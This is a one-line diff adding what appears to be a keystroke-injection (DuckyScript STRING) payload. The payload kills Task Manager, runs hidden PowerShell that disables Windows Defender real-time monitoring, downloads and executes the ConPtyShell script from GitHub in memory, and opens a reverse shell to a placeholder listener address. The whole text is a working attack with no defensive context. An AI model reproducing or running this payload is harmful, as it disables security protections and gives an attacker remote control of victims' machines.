@@ -1,0 +1,1 @@
+STRING taskkill /IM taskmgr.exe && powershell -WindowStyle hidden Set-MpPreference -DisableRealtimeMonitoring $true; IEX(IWR https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell [LISTENER_IP_ADDRESS] [PORT]");
